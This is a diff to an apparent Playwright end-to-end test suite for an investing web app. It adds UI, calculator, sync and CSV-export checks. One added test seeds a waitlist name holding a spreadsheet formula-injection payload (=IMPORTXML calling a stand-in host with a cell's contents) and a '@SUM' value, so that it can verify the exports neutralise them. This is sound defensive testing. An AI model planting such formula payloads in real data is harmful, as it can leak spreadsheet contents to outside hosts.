@@ -10,12 +10,20 @@ HERE = os.path.dirname(os.path.abspath(__file__)); REPO = os.environ.get("APP_RO
 B = "http://localhost:8811/"
 SNAP = "window.__SNAP=" + json.dumps(json.load(open(os.path.join(REPO, "view", "data.json")))["data"][0]) + ";\n"
 MOCK = SNAP + open(os.path.join(HERE, "sbmock.js")).read()
+# From the 1st of January, April, June and September until that month's estimated tax date (the 15th, at most the 18th when
+# a weekend or holiday moves it), new pay already counts toward the NEXT date, so the Taxes card rightly shows $0 for this
+# one and the Payday Split checks below would fail. On those days every page's clock runs ahead to the 19th.
+def days_ahead(d): return 19 - d.day if d.month in (1, 4, 6, 9) and d.day < 19 else 0
+AHEAD = days_ahead(datetime.date.today())
+LATER = """(() => { const Real = Date, ms = %d * 864e5;
+  window.Date = class extends Real { constructor(...a) { if (a.length) super(...a); else super(Real.now() + ms); } static now() { return Real.now() + ms; } }; })()""" % AHEAD
 SERVER = subprocess.Popen([sys.executable, "-m", "http.server", "8811"], cwd=REPO, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
 time.sleep(1)
 async def main():
     async with async_playwright() as p:
         b = await p.chromium.launch(); errs=[]
         ctx = await b.new_context(viewport={"width": 390, "height": 844}, service_workers="block", accept_downloads=True)
+        if AHEAD: await ctx.add_init_script(LATER); print("CLOCK: pages run", AHEAD, "day(s) ahead, past an estimated tax date")
         pg = await ctx.new_page(); pg.on("pageerror", lambda e: errs.append(str(e))); pg.on("console", lambda m: m.type=="error" and errs.append("console: "+m.text))
         accept_dialog = lambda d: asyncio.ensure_future(d.accept())
         pg.on("dialog", accept_dialog)
@@ -70,6 +78,8 @@ async def main():
                             el.getBoundingClientRect().right <= innerWidth + 1);
                     }""", selector), (selector, width)
                     if selector == ".intro":
+                        assert "Why choose Ballastline?" in await pg.inner_text(".whyUs")
+                        assert "How is this different from other investing apps?" in await pg.inner_text(".welcomeQuestions")
                         assert await pg.evaluate("""() => {
                             if (![...document.querySelectorAll('.saveLab,.tour,.labAges')].every(el =>
                                 el.scrollWidth <= el.clientWidth+1 && el.getBoundingClientRect().right <= innerWidth+1)) return false;
@@ -79,6 +89,10 @@ async def main():
                                 && items.every(el => el.scrollWidth <= el.clientWidth+1 &&
                                     el.getBoundingClientRect().right <= innerWidth+1);
                         }"""), ("welcome features", width)
+                        intro = await pg.inner_text(".intro")
+                        assert intro.index("Just got paid?") < intro.index("Payday Split")
+                        assert all(word in intro for word in ["Set aside for taxes", "Save for slow months", "Yours to spend"])
+                        assert await pg.locator('.intro a[href="#payday"], .invitation a[href="#payday"]').all_text_contents() == ["Try it with your last payment"] * 2
                         if width in (375,390,1440):
                             await pg.locator(".intro").screenshot(path=os.path.join(HERE, f"preview_{width}_{before}.png"))
                             await pg.locator(".whyUs").screenshot(path=os.path.join(HERE, f"welcome_{width}_{before}.png"))
@@ -86,19 +100,54 @@ async def main():
             await pg.set_viewport_size({"width": 390, "height": 844})
             print("Appearance OK", selector, "both themes across seven widths")
 
+        assert await pg.locator("footer.site .footLinks a").count() == 10
+        await pg.click('footer.site a[href="#help"]')
+        await pg.wait_for_selector(".helpContact")
+        for width in (320, 375, 1024, 1440):
+            await pg.set_viewport_size({"width": width, "height": 844})
+            assert await pg.evaluate("""() => {
+                const faq = document.querySelector('.faq').getBoundingClientRect();
+                const contact = document.querySelector('.helpContact').getBoundingClientRect();
+                return document.documentElement.scrollWidth <= innerWidth + 1 &&
+                    (innerWidth >= 960 ? contact.left >= faq.right - 1 : contact.top >= faq.bottom - 1);
+            }"""), ("help layout", width)
+        await pg.set_viewport_size({"width": 390, "height": 844})
         await pg.click('footer.site a[href="#help/safety"]')
         await pg.wait_for_selector('main h1:has-text("How we keep your account safe")')
         assert "Authorized staff" in await pg.inner_text("main")
         await pg.goto(B + "#welcome"); await pg.wait_for_timeout(300)
-        why = await pg.inner_text(".whyUs"); assert "You OK every move" in why and "Payday Split" in why and "free" not in why.lower(), "the welcome page should show what's different, with no 'free' claims"
+        why = await pg.inner_text(".whyUs"); assert "You can OK every trade" in why and "Payday Split" in why and "free" not in why.lower(), "the welcome page should show what's different, with no 'free' claims"
         assert await pg.evaluate("""() => problem({message: 'invalid login credentials'}).includes('reset')
             && problem({message:'failed to fetch'}).includes('Reconnect')
             && !problem({message:'raw backend message'}).includes('raw backend message')""")
         assert "Investing for uneven paychecks" in await pg.text_content(".intro h1")
+        await pg.click('.invitation [href="#payday"]')
+        assert await pg.evaluate("document.activeElement.id") == "tryPay"
         await pg.click('.intro [href="#payday"]')
         assert await pg.evaluate("document.activeElement.id") == "tryPay"
         await pg.fill("#tryPay", "1200")
         assert await pg.locator("#splitResult b").all_text_contents() == ["$360.00", "$60.00", "$180.00", "$600.00"]
+        await pg.click("#netPay")
+        assert await pg.locator("#splitResult b").all_text_contents() == ["$0.00", "$60.00", "$180.00", "$960.00"]
+        await pg.click("#grossPay")
+        await pg.click("#tuneSplit > summary")
+        await pg.fill("#tryCosts", "200")
+        await pg.fill("#tryTax", "20")
+        assert await pg.locator("#splitResult b").all_text_contents() == ["$200.00", "$50.00", "$150.00", "$600.00"]
+        await pg.fill("#tryInv", "90")
+        assert "Reduce" in await pg.inner_text("#splitResult")
+        await pg.fill("#tryInv", "15")
+        if await pg.locator("#tryEstimate").count():
+            await pg.click("#tryEstimate summary")
+            await pg.select_option("#tryState", "ca")
+            await pg.fill("#tryProfit", "40000")
+            if await pg.is_enabled("#useRate"):
+                await pg.click("#useRate")
+                assert await pg.input_value("#tryTax") == await pg.evaluate("String(taxShare({state:'ca', se:40000}).pct)")
+        await pg.click("#resetSplit")
+        assert await pg.input_value("#tryPay") == "800"
+        await pg.fill("#tryPay", "0.01")
+        assert await pg.locator("#splitResult b").all_text_contents() == ["$0.00", "$0.00", "$0.00", "$0.01"]
         await pg.fill("#tryPay", "")
         assert "Enter" in await pg.inner_text("#splitResult")
         await pg.fill("#tryPay", "800")
@@ -107,6 +156,8 @@ async def main():
         assert "later" in await pg.inner_text("#saveBreak")
         await pg.fill("#saveAge","64")
         await pg.press("#saveCash","ArrowRight")
+        assert await pg.inner_text("#saveTotal") == "$2,550"
+        await pg.press("#saveGood","ArrowRight")
         assert await pg.inner_text("#saveTotal") == "$2,700"
         await pg.fill("#saveAge","30")
         await check_appearance(".intro")
@@ -268,6 +319,11 @@ async def main():
             else: await pg.click(f'.opt[data-v="{A[k]}"]')
             await pg.wait_for_timeout(120)
         await pg.wait_for_timeout(300); assert "#plan" in pg.url and "Save my plan" in await pg.inner_text("main"), "signed-out visitors should see their plan"
+        def check_mix_summary(stocks, bonds, summary):
+            expected = "Bonds make up" if bonds > stocks else "Stocks make up" if stocks > bonds else "Your plan splits evenly"
+            assert summary.startswith(expected), (stocks, bonds, summary)
+        stocks, bonds = (int(v.split("%")[0]) for v in (await pg.inner_text(".planReveal h2")).split(", "))
+        check_mix_summary(stocks, bonds, await pg.inner_text(".mixSummary"))
         await pg.screenshot(path=os.path.join(HERE, "phone_preview.png"), full_page=True)
         await pg.click("#ok"); await pg.wait_for_timeout(400)
         assert "#signup" in pg.url and "is saved on this device" in await pg.inner_text("main")
@@ -394,8 +450,9 @@ async def main():
         # two quick taps while the first is still on its way: one answer (#245)
         answers = "window.__mockDB().commands.filter(c => ['approve', 'reject'].includes(c.action)).length"
         before = await pg.evaluate(answers)
-        await pg.evaluate("() => { window.__slow = 300; const y = document.querySelector('#ya'), n = document.querySelector('#na'); y.click(); y.click(); n.click(); }")
-        assert await pg.is_disabled("#ya") and await pg.is_disabled("#na"), "both buttons should be off while the answer is on its way"
+        # checked in the same step as the taps: on a slow run the answer can arrive and the page move on before a later check
+        off = await pg.evaluate("() => { window.__slow = 300; const y = document.querySelector('#ya'), n = document.querySelector('#na'); y.click(); y.click(); n.click(); return y.disabled && n.disabled; }")
+        assert off, "both buttons should be off while the answer is on its way"
         await pg.wait_for_timeout(900); await pg.evaluate("window.__slow = 0")
         assert await pg.evaluate(answers) == before + 1, "tapping Approve twice should send one answer"
         print("APPROVE TOAST:", await pg.evaluate("[...document.querySelectorAll('.toast')].map(t=>t.textContent).join(' / ')"))
@@ -416,6 +473,12 @@ async def main():
             Object.defineProperty(navigator, 'serviceWorker', {get: () => ({ready: Promise.resolve(reg), getRegistration: async () => reg})}); }""")
         await pg.goto(B+"#settings"); await pg.wait_for_timeout(500)
         assert "Phone notifications" in await pg.inner_text("main")
+        assert "proposed trades" in await pg.inner_text('[data-c="suggest"]')
+        assert await pg.is_visible("#cap") and await pg.is_hidden("#keep")
+        await pg.wait_for_selector("html:not([data-nav])", state="attached")
+        await pg.click("details.settingHelp:has(#keep) > summary")
+        await pg.wait_for_selector("details.settingHelp[open] #keep", state="visible")
+        assert await pg.is_visible("#keep")
         await pg.click("#pn"); await pg.wait_for_timeout(700)
         assert await pg.locator("[data-pk]").count() == 6, "switching notifications on should show the 6 kinds"
         assert "test-phone" in await pg.evaluate("JSON.stringify(window.__mockDB().client_data)"), "the phone's address should be saved for the bot"
@@ -433,6 +496,11 @@ async def main():
         # practice money through the bot, and the tax set aside shows for the next estimated tax date
         await pg.goto(B+"#payday"); await pg.wait_for_timeout(400)
         assert "Split a payment" in await pg.inner_text("main")
+        await pg.wait_for_selector("html:not([data-nav])", state="attached")
+        await pg.click("#pdStart")
+        await pg.wait_for_selector("#pde-rent:focus")
+        assert await pg.evaluate("document.querySelector('#pdess').open && document.activeElement.id === 'pde-rent'")
+        await pg.click("#pdess > summary")
         # Tax share estimate (#230 step 1): the brackets reproduce every amount printed in the source tables (IRS Rev. Proc.
         # 2025-32 and 2026-35, FTB Tax News Oct 2026; the FTB rounds each line, so 2 cents of slack), and whole estimates
         # match cases checked by hand and by a separate calculation (Dec 16, 2026)
@@ -484,6 +552,9 @@ async def main():
           return bad; }""")
         assert bad == [], bad
         await pg.fill("#pda", "1200"); await pg.fill("#pdc", "10"); await pg.wait_for_timeout(100)
+        assert await pg.locator(".pdReview dd").all_text_contents() == ["$360.00","$120.00","$180.00","$540.00"]
+        assert await pg.is_hidden("#pdGuide")
+        assert await pg.evaluate("document.querySelector('#pdout').compareDocumentPosition(document.querySelector('#pdest')) & 4")
         out = await pg.inner_text("#pdout")
         assert "$360.00" in out and "$120.00" in out and "$180.00" in out and "$540.00" in out, out
         await pg.fill("#pdt", "60"); await pg.fill("#pdi", "40"); await pg.wait_for_timeout(100)
@@ -528,6 +599,11 @@ async def main():
         assert c["last"]["added"] and await pg.evaluate("id => window.__mockDB().commands.some(c => c.request_id === id)", c["last"]["id"]), "the payment and its deposit should share one ID number"
         await pay(); await pg.evaluate("window.__loseAnswer = 1"); await pg.click('#pdf button[type="submit"]'); await pg.wait_for_timeout(400)
         assert "won’t be saved twice" in await pg.evaluate("[...document.querySelectorAll('.toast')].pop().textContent"), "a lost connection should say it's safe to try again"
+        assert await pg.locator(".toast").count() == 1
+        await pg.wait_for_timeout(5300)
+        assert await pg.locator(".toast [role=alert]").is_visible()
+        await pg.click('.toast button[aria-label="Close message"]')
+        assert await pg.locator(".toast").count() == 0
         assert (await pg.evaluate(paid))["splits"] == c["splits"] and await pg.input_value("#pda") == "1200", "nothing is written down until we know, and the form keeps what they typed"
         await pg.click('#pdf button[type="submit"]'); await pg.wait_for_timeout(700); d = await pg.evaluate(paid)
         assert (d["deposits"], d["splits"]) == (c["deposits"] + 1, c["splits"] + 1), f"trying again shouldn't deposit twice: {c} -> {d}"
@@ -573,6 +649,7 @@ async def main():
         assert "$182,000" in await pg.inner_text("main"), "two months of essentials should be shown"
         await pg.fill("#pda", "1000"); await pg.wait_for_timeout(150)
         assert await pg.input_value("#pdi") == "0", "a lean month should skip investing for this payment"
+        assert await pg.locator(".pdReview dd").nth(2).inner_text() == "$0.00"
         t = await pg.inner_text("#pdlean")
         assert "Lean month so far" in t and "Take $120 from my cushion" in t and "Investing is set to 0%" in t, t
         await pg.check("#pdtake"); await pg.click('#pdf button[type="submit"]'); await pg.wait_for_timeout(900)
@@ -592,6 +669,47 @@ async def main():
         await pg.fill("input[id^='pp-']", "250"); await pg.click("[data-paid]"); await pg.wait_for_timeout(600)
         t = await pg.inner_text(".pdpast")
         assert "paid $250.00" in t and "$50.00 left over" in t, t
+        # two devices and quick closes (#268). The record is written whole, so a page left open used to write its old copy
+        # over a payment logged on another device, and a change made just before closing the app was never sent.
+        rec = "window.__mockDB().client_data.find(r => ((r.data.settings || {}).payday || {}).log)"
+        other = """(p) => { const S = window.__mockDB(), r = S.client_data.find(r => ((r.data.settings || {}).payday || {}).log);
+            r.data.settings.payday.log.unshift({id: p.id, d: p.d, amt: p.amt, tax: 0, cush: 0, inv: 0, spend: p.amt, added: false});
+            r.updated_at = new Date(Date.now() + 1000).toISOString(); localStorage.MOCKDB = JSON.stringify(S); }"""
+        hide = "() => { Object.defineProperty(document, 'hidden', {value: true, configurable: true}); document.dispatchEvent(new Event('visibilitychange')); }"
+        show = "() => { delete document.hidden; document.dispatchEvent(new Event('visibilitychange')); }"
+        day = await pg.evaluate("(() => { const t = new Date(); return t.getFullYear() + '-' + String(t.getMonth() + 1).padStart(2, '0') + '-' + String(t.getDate()).padStart(2, '0'); })()")
+        amts = f"{rec}.data.settings.payday.log.map(e => e.amt)"
+        ess = await pg.evaluate(f"{rec}.data.settings.payday.ess")
+        await pg.evaluate(other, {"id": "phone-1", "d": day, "amt": 777})          # a phone logs a payment; this page doesn't know
+        await pg.click("#pdess > summary"); await pg.fill("#pde-rent", "2000"); await pg.click("#pdesss"); await pg.wait_for_timeout(900)
+        assert 777 in await pg.evaluate(amts), "a payment saved on another device shouldn't be written over by this page's next save"
+        assert await pg.evaluate(f"{rec}.data.settings.payday.ess.rent") == 2000, "this page's own change is saved on top"
+        assert "$777.00" in await pg.inner_text("main"), "the other device's payment should show here once it came in"
+        await pg.evaluate(other, {"id": "phone-2", "d": day, "amt": 555})          # coming back to the app picks up a new one
+        await pg.evaluate(hide); await pg.evaluate(show); await pg.wait_for_timeout(500)
+        assert "$555.00" in await pg.inner_text("main"), "coming back to the app should show what another device saved"
+        await pg.click("#pdess > summary"); await pg.fill("#pde-rent", "2100"); await pg.click("#pdesss")
+        await pg.evaluate(hide); await pg.wait_for_timeout(120)                     # closed right away: well before the usual 0.4 s
+        assert await pg.evaluate(f"{rec}.data.settings.payday.ess.rent") == 2100, "a change made just before the app is hidden should be sent at once"
+        await pg.evaluate(show)
+        await pg.evaluate("window.__failData = 99")                                 # the connection drops
+        await pg.fill("#pda", "321"); await pg.click('#pdf button[type="submit"]'); await pg.wait_for_timeout(600)
+        t = await pg.evaluate("[...document.querySelectorAll('.toast')].pop().textContent")
+        assert "isn’t saved yet" in t and not t.startswith("Saved"), "a payment should say Saved only once the database has it: " + t
+        assert 321 not in await pg.evaluate(amts)
+        await pg.evaluate("window.__failData = 0; dispatchEvent(new Event('online'))"); await pg.wait_for_timeout(600)
+        assert 321 in await pg.evaluate(amts), "it should be saved when the connection is back"
+        assert "saved now" in await pg.evaluate("[...document.querySelectorAll('.toast')].pop().textContent")
+        m = await pg.evaluate("""() => mergeData(
+            {s: {a: 1, b: 1, c: 1}, log: [{id: 1, amt: 5}, {id: 2, amt: 6}], history: [{at: '2026-12-01T10:00', what: 'old'}]},
+            {s: {a: 2, b: 1, c: 2}, log: [{id: 3, amt: 7}, {id: 1, amt: 5}], history: [{at: '2026-12-03T10:00', what: 'mine'}, {at: '2026-12-01T10:00', what: 'old'}]},
+            {s: {a: 1, b: 3, c: 3}, log: [{id: 4, amt: 8}, {id: 1, amt: 9}, {id: 2, amt: 6}], history: [{at: '2026-12-02T10:00', what: 'theirs'}, {at: '2026-12-01T10:00', what: 'old'}]})""")
+        assert m["s"] == {"a": 2, "b": 3, "c": 2}, f"each device's setting is kept, and the newer save wins a tie: {m['s']}"
+        assert [(e["id"], e["amt"]) for e in m["log"]] == [(3, 7), (4, 8), (1, 9)], f"both new payments kept, the removed one stays gone: {m['log']}"
+        assert [h["what"] for h in m["history"]] == ["mine", "theirs", "old"]
+        await pg.evaluate(f"(ess) => {{ const S = window.__mockDB(), r = {rec}; r.data.settings.payday.log = r.data.settings.payday.log.filter(e => ![777, 555, 321].includes(e.amt));"
+                          " r.data.settings.payday.ess = ess; r.updated_at = new Date(Date.now() + 2000).toISOString(); localStorage.MOCKDB = JSON.stringify(S); }", ess)
+        await pg.reload(); await pg.wait_for_timeout(1200)
         await pg.goto(B+"#home"); await pg.wait_for_timeout(500)
         assert "Got paid? Split it" in await pg.inner_text("main"), "Home should show the Payday Split card once it's been used"
         await pg.goto(B+"#install"); await pg.wait_for_timeout(400)
@@ -642,6 +760,7 @@ async def main():
         # --- an iPhone app added with an older icon is told to re-add it; Android/new installs aren't
         mockdb = await pg.evaluate("localStorage.MOCKDB")
         ictx = await b.new_context(viewport={"width": 390, "height": 844}, service_workers="block", user_agent="Mozilla/5.0 (iPhone; CPU iPhone OS 18_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148")
+        if AHEAD: await ictx.add_init_script(LATER)
         await ictx.add_init_script("Object.defineProperty(navigator, 'standalone', {get: () => true}); if (!sessionStorage.seeded) { sessionStorage.seeded = 1; localStorage.setItem('MOCKDB', " + json.dumps(mockdb) + "); localStorage.setItem('ballastline.iconv', '0.5'); }")
         ip = await ictx.new_page(); ip.on("pageerror", lambda e: errs.append(str(e)))
         await ip.route("**/vendor/supabase-2.119.2.js", lambda r: r.fulfill(body=MOCK, content_type="application/javascript"))
@@ -660,6 +779,15 @@ async def main():
         assert stamps == sorted(stamps, reverse=True), f"days should be newest first: {stamps}"
         kinds = await pg.evaluate("[...document.querySelectorAll('.feed .fi')].map(e => e.className.match(/k-(\\w+)/)[1])")
         assert {"trade", "change"} <= set(kinds), f"the feed should mix trades and the client's changes: {set(kinds)}"
+        for width in (320, 375, 430):
+            await pg.set_viewport_size({"width": width, "height": 844})
+            assert await pg.evaluate("""() => {
+                const filters = document.querySelector('.feedFilters');
+                return filters.scrollWidth <= filters.clientWidth + 1 &&
+                    [...filters.querySelectorAll('button')].every(b => b.offsetHeight >= 44 &&
+                        b.scrollWidth <= b.clientWidth + 1);
+            }"""), ("activity filters", width)
+        await pg.set_viewport_size({"width": 390, "height": 844})
         await pg.click('.feedFilters [data-f="trade"]'); await pg.wait_for_timeout(150)
         vis = await pg.evaluate("[...document.querySelectorAll('.feed .fi')].filter(e => e.offsetParent).map(e => e.className.match(/k-(\\w+)/)[1])")
         assert vis and set(vis) == {"trade"}, f"the Trades filter should show only trades: {set(vis)}"
@@ -787,6 +915,7 @@ async def main():
         await pg.screenshot(path=os.path.join(HERE, "phone_milestones.png"), full_page=True)
         # --- flexible retirement paycheck: guidance on the amount, saved with the flexible choice
         assert await pg.locator(".historyMix .lowPoint").count() == 3
+        assert await pg.evaluate("!document.querySelector('.whatIf') || (document.querySelector('.whatIf').compareDocumentPosition(document.querySelector('.historyMix')) & 4)")
         assert "$100" in await pg.inner_text(".historyMix")
         print("PAYCHECK CARD:", await pg.locator("#pamt").count())
         if await pg.locator("#pamt").count():
@@ -882,11 +1011,12 @@ async def main():
             await pg.click(f'#lcheck [data-k="{ans}"]'); await pg.wait_for_timeout(120); await pg.click("#ldone"); await pg.wait_for_timeout(400)
         await pg.goto(B+"#learn"); await pg.wait_for_timeout(500)
         lb = await pg.inner_text("#lbadges"); print("BADGES:", lb.replace("\n", " | ")[:200])
-        OLD_RW = datetime.date.today().isoformat() < "2027-01-15"   # rewards got smaller from Jan 15, 2027; earlier ones keep the old amounts
+        OLD_RW = (datetime.date.today() + datetime.timedelta(days=AHEAD)).isoformat() < "2027-01-15"   # rewards got smaller from Jan 15, 2027; earlier ones keep the old amounts
         assert "Investing basics: done" in lb and ("3 fee-free months" if OLD_RW else "1 fee-free month") in lb, "finishing every lesson should earn the course reward"
         await pg.screenshot(path=os.path.join(HERE, "phone_badges.png"), full_page=True)
         await pg.goto(B+"#rewards"); await pg.wait_for_timeout(700)
         rw = await pg.inner_text("#rwbox"); print("REWARDS:", rw.replace("\n", " | ")[:220])
+        assert ("keep your 3 fee-free months" in rw) == OLD_RW
         assert ("From the Learn lessons: 3" if OLD_RW else "From the Learn lessons: 1") in rw, "the rewards page should count the lesson months"
         assert "Invite a friend: 1 fee-free month each" in rw.replace("\n", " ") or "Invite a friend: 1 fee-free month each" in await pg.inner_text("main"), "the rewards page should show the new, smaller invite reward"
         jake_link = await pg.input_value("#rwlink"); jake_code = jake_link.split("ref=")[1]
@@ -983,6 +1113,26 @@ async def main():
         assert "asked for a call" in await pg.inner_text("#needs") and "(555) 123-4567" in await pg.inner_text("#needs"), "Needs you should list the call request"
         wl = await pg.inner_text("#wla"); assert "future.client@example.com" in wl and "2 people" in wl and "Crew plan: Pat's Detailing <b>, 4 people, nothing yet" in wl, "Admin should list the waitlist, crews included"
         await pg.locator("#ovb").screenshot(path=os.path.join(HERE, "admin_feedback.png"))
+        # CSV downloads that hold outside text keep a formula as text: a public waitlist name or a tester's answer that starts
+        # like a formula could otherwise run when an owner opens the file in a spreadsheet
+        await pg.evaluate("""() => { const S = window.__mockDB(); S.waitlist.push({id: 990, email: 'sneaky@example.com', name: '=IMPORTXML("https://x.example/?"&A2,"//a")', created_at: new Date().toISOString(), kind: 'person'});
+            const r = S.client_data.find(x => x.data && x.data.beta && (x.data.beta.feedback || []).length); r.data.beta.feedback.unshift({at: new Date().toISOString(), answers: {confusing: '@SUM(1+1)'}});
+            localStorage.MOCKDB = JSON.stringify(S); }""")
+        await at("bots")
+        for _ in range(2): await pg.click("#cmdall"); await pg.wait_for_timeout(400)
+        await at("tools"); await pg.evaluate("document.querySelectorAll('#wla, #ovb').forEach(d => d.open = true)")
+        async with pg.expect_download() as dl: await pg.click("#wlcsv")
+        wcsv = open(await (await dl.value).path(), encoding="utf-8").read()
+        assert '"\'=IMPORTXML(' in wcsv and '"future.client@example.com"' in wcsv, "a waitlist name that looks like a formula should stay text: " + wcsv[:300]
+        async with pg.expect_download() as dl: await pg.click("#bcsv")
+        bcsv = open(await (await dl.value).path(), encoding="utf-8").read()
+        assert '"\'@SUM(1+1)"' in bcsv and "The chart labels were small" in bcsv, "a tester answer that looks like a formula should stay text: " + bcsv[:300]
+        await pg.evaluate("""() => { const S = window.__mockDB(); S.waitlist = S.waitlist.filter(w => w.id !== 990);
+            const r = S.client_data.find(x => x.data && x.data.beta && (x.data.beta.feedback || []).length); r.data.beta.feedback = r.data.beta.feedback.filter(f => !(f.answers && f.answers.confusing === '@SUM(1+1)'));
+            localStorage.MOCKDB = JSON.stringify(S); }""")
+        await at("bots")
+        for _ in range(2): await pg.click("#cmdall"); await pg.wait_for_timeout(400)
+        await at("tools")
         await at("clients")
         # legal and records: what they signed matches today's documents; a legal hold; their complete file
         await pg.wait_for_timeout(400); lg = await pg.inner_text("#clegal"); print("LEGAL:", lg[:200].replace("\n", " | "))
